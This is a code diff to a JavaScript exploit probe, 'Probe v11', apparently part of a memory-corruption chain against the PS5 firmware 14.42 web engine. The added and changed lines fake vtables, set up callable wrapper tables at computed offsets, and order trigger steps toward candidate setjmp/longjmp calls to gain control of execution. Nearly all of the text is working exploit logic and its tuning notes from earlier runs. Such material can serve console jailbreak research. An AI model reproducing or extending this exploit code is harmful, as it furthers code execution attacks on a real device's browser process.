@@ -1,26 +1,30 @@
-// Probe v10: K1 trigger steps for PS5 14.42 (relay, callable, setjmp,
-// longjmp, bisect). Loaded after k1-locate-v7.js and k1-diag-v8.js (attr
+// Probe v11: K1 trigger steps for PS5 14.42 (control, relay, callable,
+// setjmp, longjmp). Loaded after k1-locate-v7.js and k1-diag-v8.js (attr
 // probe, sync marks, step helpers). Replaces fr_sync_cycle (captures the
 // cycle-5 target FontFace) and fr_scan_got (v6 scan, then k1_run_test).
 // Runs 9 and 10 stopped in steps that used a stage copy of the client
-// vtable, so steps 1-3 use the real fake client vtable (fr_fake_client_vt)
-// and the k1 callable wrapper layout of elnino 14.20/14.22/14.23
-// (W+0 = callable table, W+8 = argument, W+0x10 = function; table slot2 =
-// call-[W+0x10]([W+8]) thunk):
+// vtable; v10 (runs 11/12) used the real fake client vtable and survived
+// step 1, but the relay missed: arg10 0x21, c28 0x100 (balanced ref/deref),
+// g78=0, g7c=512, cfOp 7 -> 2, cfMax 1024. Steps 1b/2/3 were skipped and the
+// 4A fallback (stage vtable copy) killed the WebProcess. Probe v11:
+//   step 0 (3c): control. One 'sa' trigger with the REAL client table, then
+//     k1_cf_counts: shows the op-count steps iterateClients adds per client.
 //   step 1: relay probe. Fake stage vtable with slot2 = real client ref
 //     (client slot 6); ref(rdi=W) moves the u32 at W+0x10 0x21 -> 0x22.
 //     No libc call and no unverified code pointer.
-//   step 1b: callable probe. Uses the candidate callable table (VT-0x3e878,
-//     0x8180 below the observer wrapper vtable, slot0 = empty stub, slot2 =
-//     VT-0x29a9078) and calls clientRef(argObj): argObj+0x10 0x21 -> 0x22.
+//   step 1b: callable probe. Runs after step 1 even if step 1 misses. Uses
+//     the candidate callable table (VT-0x3e878, 0x8180 below the observer
+//     wrapper vtable, slot0 = empty stub, slot2 = VT-0x29a9078) and calls
+//     clientRef(argObj): argObj+0x10 0x21 -> 0x22.
 //   step 2: setjmp capture. W+8 = jmp_buf at stage g+0x800 (separate from W),
-//     W+0x10 = candidate setjmp.
+//     W+0x10 = candidate setjmp. Runs if step 1b hits.
 //   step 3: longjmp. Same wrapper and trigger kind as step 2, same jmp_buf.
-//   fallback (only if step 1 misses): stage vtable bisect 4A..4E.
-// k1_exec calls k1_do_fire at one call site for every step, so the setjmp
-// and longjmp calls use the same JS/C stack chain. Each step has a sync mark
-// before the trigger and after it; the last K1-SYNC-* or K1-POST-* beacon
-// in the host log names the step that ran.
+//     Runs if step 2 gives ok=1.
+//   The fallback probes 4A..4E are gone. k1_exec calls k1_do_fire at one
+//   call site for steps 1-3, so the setjmp and longjmp calls use the same
+//   JS/C stack chain. Each step has a sync mark before the trigger and after
+//   it; the last K1-SYNC-* or K1-POST-* beacon in the host log names the
+//   step that ran.
 
 //#region K1 test
 function k1_exec() {
@@ -100,6 +104,28 @@ function k1_exec() {
   const opOrig = rd_u32(clientsOrig, 8);
   const maxOrig = rd_u32(clientsOrig, 12);
   if (opOrig > maxOrig) throw new Error('K1_CF_COUNTS');
+
+  // 3c. Control: one 'sa' trigger while CF+0x58 is still the real client
+  // table. k1_cf_counts shows how many op-count steps iterateClients adds for
+  // the real clients (1 per client = loop ++ only; 2 per client = loop ++
+  // plus a contains() check).
+  const hdrOrig = fr_read_memory(tableOrig - 16, 16, 'K1-CLIENT-HDR');
+  const realKey = rd_u32(hdrOrig, 4);
+  const realSize = rd_u32(hdrOrig, 12);
+  const ctrlErr = k1_do_fire('sa');
+  const ctrlCnt = k1_cf_counts(fr_cf);
+  fr_log(
+    'MEASURE-K1-CTRL',
+    'kind=sa|key=' + realKey +
+      '|size=' + realSize +
+      '|opBefore=' + opOrig +
+      '|maxBefore=' + maxOrig +
+      '|opAfter=' + ctrlCnt.op +
+      '|maxAfter=' + ctrlCnt.max +
+      '|err=' + ctrlErr +
+      '|cycles=' + fr_stage,
+  );
+
   let wired = false;
   let relayOk = 0;
   let callOk = 0;
@@ -163,11 +189,6 @@ function k1_exec() {
     // JS/C stack chain; prepare/finish only touch the stage buffer and logs.
     const diag = k1_diag_make({ stageView, stageRaw, backing, vt, cf: fr_cf });
     const steps = [{ op: 'relay', kind: 'sa' }];
-    const dropOps = (from, ops) => {
-      for (let k = steps.length - 1; k > from; k--) {
-        if (ops.indexOf(steps[k].op) >= 0) steps.splice(k, 1);
-      }
-    };
     for (let si = 0; si < steps.length; si++) {
       const st = steps[si];
       diag.prepare(st);
@@ -175,25 +196,14 @@ function k1_exec() {
       const res = diag.finish(st, err);
       if (st.op === 'relay') {
         relayOk = res.ok ? 1 : 0;
-        if (res.ok) {
-          steps.push(
-            { op: 'callable', kind: 'sa' },
-            { op: 'setjmp', kind: 'sa', fn: sjAddr },
-            { op: 'longjmp', kind: 'sa', fn: ljAddr },
-          );
-        } else {
-          steps.push(
-            { op: 'probe', tag: '4A', kind: 'display', s4: 0, s6: 0, s7: 0 },
-            { op: 'probe', tag: '4B', kind: 'display', s4: 0, s6: 0, s7: diag.clientDeref },
-            { op: 'probe', tag: '4C', kind: 'ur', s4: diag.clientRef, s6: 0, s7: 0 },
-            { op: 'probe', tag: '4D', kind: 'sa', s4: 0, s6: diag.clientRef, s7: 0 },
-            { op: 'probe', tag: '4E', kind: 'display', s4: diag.clientRef, s6: diag.clientRef, s7: 0 },
-          );
-        }
+        // The relay is only a safe stand-in for the callable probe. Always
+        // run the callable step next (elnino wrapper table).
+        steps.push({ op: 'callable', kind: 'sa' });
       } else if (st.op === 'callable') {
         callOk = res.ok ? 1 : 0;
-        if (!res.ok) {
-          dropOps(si, ['setjmp', 'longjmp']);
+        if (res.ok) {
+          steps.push({ op: 'setjmp', kind: 'sa', fn: sjAddr });
+        } else {
           fr_log('MEASURE-K1-SKIP', 'libc=1|reason=callable_not_ok|cycles=' + fr_stage);
         }
       } else if (st.op === 'setjmp') {
@@ -202,8 +212,9 @@ function k1_exec() {
         sjRsp = res.rsp;
         sjCw = res.cw;
         sjMx = res.mx;
-        if (!res.ok) {
-          dropOps(si, ['longjmp']);
+        if (res.ok) {
+          steps.push({ op: 'longjmp', kind: 'sa', fn: ljAddr });
+        } else {
           fr_log('MEASURE-K1-SKIP', 'longjmp=1|reason=setjmp_not_ok|cycles=' + fr_stage);
         }
       } else if (st.op === 'longjmp') {
